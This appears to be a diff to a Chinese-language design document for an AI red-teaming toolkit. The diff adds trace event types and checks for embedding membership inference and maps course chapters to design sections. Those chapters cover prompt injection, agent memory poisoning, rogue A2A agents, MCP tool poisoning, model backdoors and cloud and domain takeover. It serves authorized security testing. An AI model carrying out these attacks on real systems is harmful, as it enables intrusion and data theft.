@@ -3813,7 +4008,7 @@ Web App、Agent UI、MCP Apps 等目标往往没有可直连 API，必须先登�
 ```python
 @dataclass
 class TraceEvent:
-    kind: str          # message / plan / plan_deviation / verification_skipped / tool_hallucination / tool_call / tool_result / state / state_integrity / loop_budget / observation_provenance / usage / identity / retrieval / network / dom / http / repo / fingerprint / finding / guardrail / memory_read / memory_write / session / ingested / agent_message / handoff / registry / agent_card / workflow_step / dns / artifact / ingest / ingest_job / chunk / embedding / index / ranking / index_tamper / index_pollution / rerank / context / position / retrieval_chain / decision_diff / hidden_content / citation / redaction / embedding_export / model_fingerprint / triage / inversion / membership / canary / completion / ppl / mcp_config / mcp_protocol / mcp_tool / mcp_description / mcp_permission / mcp_app / mcp_chain / chain / path / toctou / uri_scheme / mime_type / subscription / transport / framing / repo_commit / model_load / training / tokenizer / adapter / scanner / scan_run / probe_result / detector / assertion / generation / judge_consistency / baseline_metric / sandbox / iam / cloud_api / cloud_secret / k8s_api / k8s_rbac / pod / sidecar / gpu / container / assumption / component / trust_boundary / attack_path / brief / campaign / stage / credential / pivot / cleanup / proof / query / perturbation / stream_event / ocr_text / image_region / audio_payload / transcript / translation_chain / prompt_leak / regulatory_profile / control_evidence / thought / action / observation / decision / resource_exhaustion / failure_propagation / risk_signal / gradient / watermark / mcp_telemetry / attribute / output / browser_context / auth_state / rate_limit / harness / ci_gate / standard_mapping / governance_gap / drift / trigger_fired / reflection / approval / jsonrpc_batch / resource_read / error
+    kind: str          # message / plan / plan_deviation / verification_skipped / tool_hallucination / tool_call / tool_result / state / state_integrity / loop_budget / observation_provenance / usage / identity / retrieval / network / dom / http / repo / fingerprint / finding / guardrail / memory_read / memory_write / session / ingested / agent_message / handoff / registry / agent_card / workflow_step / dns / artifact / ingest / ingest_job / chunk / embedding / index / ranking / index_tamper / index_pollution / rerank / context / position / retrieval_chain / decision_diff / hidden_content / citation / redaction / embedding_export / model_fingerprint / triage / inversion / membership / canary / completion / ppl / mcp_config / mcp_protocol / mcp_tool / mcp_description / mcp_permission / mcp_app / mcp_chain / chain / path / toctou / uri_scheme / mime_type / subscription / transport / framing / repo_commit / model_load / training / tokenizer / adapter / scanner / scan_run / probe_result / detector / assertion / generation / judge_consistency / baseline_metric / sandbox / iam / cloud_api / cloud_secret / k8s_api / k8s_rbac / pod / sidecar / gpu / container / assumption / component / trust_boundary / attack_path / brief / campaign / stage / credential / pivot / cleanup / proof / query / perturbation / stream_event / ocr_text / image_region / audio_payload / transcript / translation_chain / prompt_leak / regulatory_profile / control_evidence / thought / action / observation / decision / resource_exhaustion / failure_propagation / risk_signal / gradient / watermark / mcp_telemetry / attribute / output / browser_context / auth_state / rate_limit / harness / ci_gate / standard_mapping / governance_gap / drift / trigger_fired / reflection / approval / jsonrpc_batch / resource_read / embedding_probe / slotfill / beam / error
     turn: int
     role: str | None
     content: str | None
@@ -4068,6 +4263,9 @@ class CampaignPlan:
 | 人工审批 | `TraceEvent(kind="approval")` |
 | JSON-RPC batch | `TraceEvent(kind="jsonrpc_batch")` |
 | 资源读取 | `TraceEvent(kind="resource_read")` |
+| 嵌入推理探测 | `TraceEvent(kind="embedding_probe")` |
+| 槽位填充 | `TraceEvent(kind="slotfill")` |
+| Beam 搜索 | `TraceEvent(kind="beam")` |
 
 ### 10.3 接收流程
 
@@ -4322,6 +4520,9 @@ result:
 | `reflection` | self-reflection 历史是否被投毒并影响后续轮次 |
 | `batch` | JSON-RPC batch 大小/深度是否触发错误、OOM 或超时 |
 | `resource_unlisted` | 未列入 `resources/list` 的资源是否可直接读取 |
+| `embedding_membership` | 候选词嵌入与目标向量的余弦、margin、z、separation、共识 |
+| `template_similarity` | 模板恢复相似度与 Strong/Moderate 分级 |
+| `consensus_ratio` | 同一槽位在多模板/多 chunk 上的一致命中比例 |
 | `llm_judge` | 语义判定，作为辅助 |
 
 判定原则：
@@ -4446,7 +4647,7 @@ Skill 与实验都必须能落到具体阶段，否则无法判断覆盖缺口�
 4. 被操纵的潜在财务影响是什么？
 5. 适用哪些监管框架？
 6. 修复需要多长时间？
-7. 对延迟、可用性、token/调用成本的影响是什么？
+7. 对延迟、可用性、token/调用成本的影响是什么？（设计扩展；官方 Ch1 报告模板为六问）
 
 示例转换：
 
@@ -5076,18 +5277,18 @@ supply_chain = ["picklescan>=1.0", "safetensors>=0.4"]
 | Ch1 | 1.1 课程概览 | §1.4、§1.5 | 全覆盖 |
 | Ch1 | 1.2 AI 安全格局 / RAI / 业务影响 | §1.4、§12.4 | 全覆盖 |
 | Ch1 | 1.3 总结 | §18 | 全覆盖 |
-| Ch2 | 2.1 AI 系统攻击面 | §5.3、§5.9、§5.14 | 全覆盖 |
-| Ch2 | 2.2 被动侦察 | §5.3、§6.5 | 全覆盖 |
-| Ch2 | 2.3 主动侦察 | §5.3、§5.9、§5.12 | 全覆盖 |
-| Ch2 | 2.4 检测与规避 | §5.6、§9.9 | 全覆盖 |
+| Ch2 | 2.1 AI 系统攻击面 | §5.3、§5.17.1 | 全覆盖（v5.10 补讲义细节） |
+| Ch2 | 2.2 被动侦察 | §5.3、§6.5、§5.17.1 | 全覆盖 |
+| Ch2 | 2.3 主动侦察 | §5.3、§5.17.1、§5.12 | 全覆盖 |
+| Ch2 | 2.4 检测与规避 | §5.17.1、§9.9 | 全覆盖 |
 | Ch3 | 3.1 单 Agent 架构 | §5.6、§5.16.3 | 全覆盖（v5.7 关闭 G-AG-R1..R13；v5.9 补 Playbook） |
 | Ch3 | 3.2 直接提示注入 | §5.6、§6.2、§5.16.1 | 全覆盖 |
 | Ch3 | 3.3 间接提示注入 | §5.6、§6.6、§5.16.2 | 全覆盖 |
 | Ch3 | 3.4 Agent 记忆攻击 | §5.6、§15.3、§5.16.3 | 全覆盖（v5.7 关闭 G-AG-R1..R13；v5.9 补 Playbook） |
 | Ch4 | 4.1 多 Agent 架构 | §5.7 | 全覆盖 |
 | Ch4 | 4.2 A2A 枚举 | §5.7、§6.7 | 全覆盖 |
-| Ch4 | 4.3 A2A 工作流攻击 | §5.7、§9.11 | 部分覆盖（G-AG-06 A2ASecBench 待补） |
-| Ch4 | 4.4 Sales Analytics 利用 | §5.7、§9.11 | 部分覆盖（G-AG-06 待补） |
+| Ch4 | 4.3 A2A 工作流攻击 | §5.7、§5.17.2、§9.11 | 全覆盖（v5.10 补线格式/字段；A2ASecBench 为外部基准） |
+| Ch4 | 4.4 Sales Analytics 利用 | §5.7、§5.17.2、§9.11 | 全覆盖（v5.10 补 workflow/security_report） |
 | Ch4 | 4.5 Rogue Agent 注册 | §5.7、§6.7 | 全覆盖 |
 | Ch4 | 4.6 Agent Card 仿冒 | §5.7 | 全覆盖 |
 | Ch4 | 4.7 数据投毒 | §5.7、§6.6 | 全覆盖 |
@@ -5100,7 +5301,7 @@ supply_chain = ["picklescan>=1.0", "safetensors>=0.4"]
 | Ch6 | 6.4 预训练反演 | §5.9、§5.16.5 | 全覆盖（v5.7 关闭 G-INF-06；v5.9 补算法） |
 | Ch7 | 7.1 MCP 架构 | §5.10、§5.16.4 | 全覆盖 |
 | Ch7 | 7.2 工具操纵 | §5.10、§6.10、§5.16.4 | 全覆盖（v5.7 关闭 G-MCP-R1..R12；v5.9 补 payload） |
-| Ch7 | 7.3 权限滥用与约束绕过 | §5.10、§5.16.4 | 全覆盖（课程内容）；Apps/动态注册为外部补充 |
+| Ch7 | 7.3 权限滥用与约束绕过 | §5.10、§5.16.4 | 全覆盖（Apps/工具影子属课程覆盖；仅动态注册为外部补充） |
 | Ch8 | 8.1 代码执行 | §5.11、§6.11 | 全覆盖 |
 | Ch8 | 8.2 模型与数据篡改 | §5.11 | 全覆盖 |
 | Ch8 | 8.3 检测规避 | §5.11 | 全覆盖 |
@@ -5108,11 +5309,11 @@ supply_chain = ["picklescan>=1.0", "safetensors>=0.4"]
 | Ch9 | 9.2 容器与编排 | §5.12 | 全覆盖 |
 | Ch10 | 10.1 从部分情报重建目标 | §9.10、§6.13 | 全覆盖（v5.8 关闭 G-TF-05） |
 | Ch10 | 10.2 信任区与 engagement 规划 | §9.10、§9.11 | 全覆盖（v5.8 关闭 G-TF-05） |
-| Ch11 | 11.1 场景与拓扑 | §9.11、§6.14 | 全覆盖 |
-| Ch11 | 11.2 公网网站利用 | §9.11、§5.10 | 全覆盖 |
-| Ch11 | 11.3 RDS 网关 | §9.11 | 全覆盖 |
-| Ch11 | 11.4 内网枚举 | §9.11 | 全覆盖 |
-| Ch11 | 11.5 域接管 | §9.11 | 全覆盖 |
+| Ch11 | 11.1 场景与拓扑 | §9.11、§5.17.6、§6.14 | 全覆盖 |
+| Ch11 | 11.2 公网网站利用 | §9.11、§5.10、§5.17.6 | 全覆盖 |
+| Ch11 | 11.3 RDS 网关 | §9.11、§5.17.6 | 全覆盖（v5.10 补 Gateway 字段） |
+| Ch11 | 11.4 内网枚举 | §9.11、§5.17.6 | 全覆盖（v5.10 补隧道/凭据链） |
+| Ch11 | 11.5 域接管 | §9.11、§5.17.6 | 全覆盖 |
 | Ch11 | 11.6 总结 | §18.4 | 全覆盖 |
 
 补充：Ch1 列出的模型窃取、对抗 ML、实时数据流已在 §5.13 与 `model_extraction` / `adversarial_ml` / `live_stream` 目标中补齐。
@@ -5304,7 +5505,7 @@ supply_chain = ["picklescan>=1.0", "safetensors>=0.4"]
 | G-LLM-05..12 | 对抗后缀、提示词提取战术库、训练数据复述、课程配方、多模态 Stage、部分合规、输入通道 | §5.3、§5.5、§5.13、§6.2、§11（v5.7 已全部关闭；G-LLM-08 改为 `attack_recipe`） |
 | G-INF-01..07 | MIA 统计、训练数据提取、蒸馏、水印、功能提取、属性/ACL/梯度 | §5.9、§5.13、§11（v5.7 已全部关闭） |
 | G-AUT-01..04/07/08 | 浏览器驱动、持久认证、限流退避、执行隔离、CI 门禁、自动化覆盖率 | §9.7、§9.12（v5.8 已全部关闭） |
-| G-AG-04/05/06 | 资源成本、ASI 全量映射、A2ASecBench 六类 | §5.6、§5.7、§18.2（G-AG-04/05 已关闭；G-AG-06 仍待补） |
+| G-AG-04/05/06 | 资源成本、ASI 全量映射、A2ASecBench 六类 | §5.6、§5.7、§5.17.2、§18.2（G-AG-04/05 已关闭；G-AG-06 字段级缺口 v5.10 关闭，A2ASecBench 为外部基准） |
 | G-MCP-05/06/07 | `mcp_telemetry`、MCP Top10、Apps 双层 iframe | §5.10、§6.10、§18.2（v5.7 已关闭） |
 | G-TF-02/03/04 | 基线 Trace、MIT Risk Repository、七级严重度 | §10.2、§12.1、§12.5（v5.8 已关闭） |
 | G-TF-05 | 威胁建模身份链/机读字段（assumptions/roe/brief） | §9.10、§6.13（v5.8 已关闭） |
@@ -5489,3 +5690,30 @@ supply_chain = ["picklescan>=1.0", "safetensors>=0.4"]
 - §18.2 1.llm 八小节按真实标题重排；Ch3/Ch5/Ch6/Ch7 落点补 §5.16；Ch10 因 G-TF-05 关闭升为全覆盖。
 - §19.2 RAG 行标注 v5.3 已关闭，解决与 §18.2/§19.4 的矛盾。
 - 未修改实现代码；Playbook 只给方法，不含真实凭证/PII/生产目标，所有写操作需授权与清理。
+
+### 19.11 OffSec AI-300 讲义深度阅读记录（v5.10）
+
+本次直接读取 `D:\视频\OffSec   AI-300 Advanced AI Red Teaming` 下 11 份 HTML 讲义（去样式后约 1 MB 文本），逐章与设计核对，新增 §5.17 章节实战细节。讲义是课程原始材料，优先级高于转录稿。
+
+| 章节 | 讲义重点 | 设计落点 | 变更摘要 |
+|---|---|---|---|
+| Ch1 | 课程概览、三框架、RAI、业务影响 | §1.4、§12.4、§18.1 | 七问标注设计扩展；RAI 仍为标签 |
+| Ch2 | 头/健康端点、OpenAI 兼容、JS/仓库、rag.yaml、safety.yaml、指纹、SIEM | §5.17.1、§6.5 | 补具体头名、端点断言、配置键、探针句、规则号 |
+| Ch3 | Agent 五组件、注入、记忆、枚举、批量端点 | §5.6、§5.17.2 | 补 `/logs/latest`、`/kb/add`、`/summarize` 合并语义 |
+| Ch4 | A2A 三格式、workflow、SQL/OOB、链接、Rogue Agent | §5.17.2、§6.7 | 补线格式、`security_report`、`sp_configure`、端点集；注销改 `name` |
+| Ch5 | RAG 摄取/检索、投毒、碰撞、劫持、规避、混合、慢速 | §5.17.1/§5.16.2、§6.8 | 补 `/query` Top-6、Qwen2.5、UUID 回填、能力矩阵、碰撞阈值 |
+| Ch6 | 导出、指纹、分诊、模板/beam/ALGEN/Vec2Text | §5.9、§5.16.5、§6.9 | 补 Weaviate/Chroma 命令、阈值、超参、验收；拆分 canary 计数 |
+| Ch7 | MCP 配置、描述投毒、权限、路径、SSTI、Apps | §5.16.4、§5.17.3、§6.10 | 补装饰器、snippets API、Apps postMessage、SSTI 12 票；batch 版本边界 |
+| Ch8 | pickle/joblib、训练数据、LoRA、tokenizer、扫描器、后门 | §5.11、§5.17.3 | 补生成器、扫描器命令、双文件 swap、SHA 门控、LoRA 参数 |
+| Ch9 | 云 IAM、S3/Secrets/SSM、K8s、sidecar、GPU | §5.12、§5.17.4 | 补 SageMaker 提权、版本读取、namespace 对比、无 kubectl、GPU 参数 |
+| Ch10 | 假设、边界、路径、简报 | §9.10、§5.17.5、§6.13 | 补决策矩阵、CrownJewel/TrustBoundary/AttackPath 字段 |
+| Ch11 | Capstone 阶段、C2、RDS、GitLab/MSSQL、凭据链 | §9.11、§5.17.6、§6.14 | 补 stage 扩展、隧道矩阵、Gateway、交接账本；考试规范与课程分离 |
+
+一致性校验：
+
+- §5.17 的命令/字段均标注 Ch 来源；课程未覆盖项（依赖混淆、动态注册、A2ASecBench）显式标注“外部补充”。
+- §6.7 注销兼容 `name`/`agent_id`；§5.7 SQL 改为“启用或确认”；§5.16.4 batch 限定旧版本。
+- §5.9/§6.9 区分 LLM token 级 MIA 与嵌入成员推断；`canary` 拆 `alignment_pairs`/`decoder_train_samples`；Vec2Text 精度标注范围。
+- §10.2 新增 Trace `embedding_probe`/`slotfill`/`beam`；§11 新增 Check `embedding_membership`/`template_similarity`/`consensus_ratio`。
+- §12.4 第七问标注设计扩展；§18.2 Ch2/Ch4/Ch7/Ch11 落点补 §5.17；§19.2 G-AG-06 字段级缺口关闭，A2ASecBench 为外部基准。
+- 未修改实现代码；讲义中的命令/载荷只用于授权 fixture，禁止对生产目标执行。
